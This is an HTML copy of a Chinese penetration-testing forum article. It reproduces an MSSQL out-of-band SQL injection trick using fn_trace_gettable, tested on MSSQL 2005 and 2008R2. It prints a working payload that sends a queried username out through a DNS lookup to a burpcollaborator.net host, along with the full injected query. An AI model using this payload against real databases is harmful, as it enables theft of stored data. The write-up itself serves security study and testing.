@@ -1,0 +1,160 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>使用fn_trace_gettable函数对MSSQL进行OOB攻击</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>使用fn_trace_gettable函数对MSSQL进行OOB攻击</h1>
+
+<div class="meta">
+
+作者：F1tzzz
+
+<br>
+
+发布时间：2020-10-07 17:06:06
+
+<br>
+
+浏览：8841
+
+&nbsp;&nbsp;
+
+评论：3
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">使用fn_trace_gettable函数对MSSQL进行OOB攻击</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2020-10-07 17:06:06</span>
+<span class="meta_comments"><a href="articles-58190.html#comments">3</a></span>
+                        <span class="meta_author"><a href="members-profile-13896.html" title="F1tzzz" rel="author" class="article-meta-data"><i class="fa fa-user"></i>F1tzzz</a></span>
+                        <span class="meta_eyes">8841</span>
+                                                                    </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="markdown-body"><blockquote>
+<p>通常在遇到目标使用MSSQL数据库，需要进行OOB攻击的情况，都是依赖MSSQL的存储过程进行的。而今天在Tweet上看到一位老铁(@ptswarm)发的一个骚操作，使用内置函数fn_trace_gettable进行OOB，觉得很有意思，遂尝试复现并分享。</p>
+</blockquote>
+<h1>复现</h1>
+<p>下面进行简单的复现，直接使用MSSQL2005、2008R2控制台进行操作，没有Web环境。</p>
+<p>如查询语句为：</p>
+<pre><code class="language-SQL">select * from users where id='1'</code></pre>
+<p>那么插入Payload:</p>
+<p><strong>注意：这里使用UNC的路径，最后必须以xxx.trc文件名做为结尾，否则语句无法正常执行</strong></p>
+<pre><code class="language-SQL">' and exists(select * from fn_trace_gettable('\\'+(select username from users where id = 3)+'.8luqj7zqxxxxxxxxxxxxxxxx6gw4l.burpcollaborator.net\foo.trc', default))--</code></pre>
+<p>最终语句变为：</p>
+<pre><code class="language-SQL">select * from users where id='1' and exists(select * from fn_trace_gettable('\\'+(select username from users where id = 3)+'.8luqj7zqxxxxxxxxxxxxxxxx6gw4l.burpcollaborator.net\foo.trc', default))--'</code></pre>
+<h2>执行效果如下</h2>
+<h3>MSSQL2005</h3>
+<p>将ID为3的用户名（mssql2005）带入DNS请求</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2010/20100716563f444acf42de8a5a.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2010/20100716563f444acf42de8a5a.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2010/2010071656755a089506fec828.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2010/2010071656755a089506fec828.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<h3>MSSQL2008</h3>
+<p>将ID为3的用户名（mssql2008）带入DNS请求</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2010/20100716560ad4064970e5f051.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2010/20100716560ad4064970e5f051.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2010/2010071656da44ff3255e8f8d4.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2010/2010071656da44ff3255e8f8d4.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<h1>其它</h1>
+<p>源作者来自Twtter @ptswarm
+下图为原推文的截图</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2010/20100716566dd04f373416dc4e.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2010/20100716566dd04f373416dc4e.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>另外根据微软MSDN里的描述，未来版本的MSSQL会移除该函数，不论如何目前的版本下，还是多了一条OOB的路子。</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2010/2010071705fc9a231c9da3184c.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2010/2010071705fc9a231c9da3184c.png" class="size-full visible animated" width="480px"></a></div><p></p></div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Penetration-articles.html">渗透测试</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/01/38/96_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-13896.html"><span>F1tzzz</span></a><span class="posts">6篇文章</span><span class="posts">66篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn"></span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
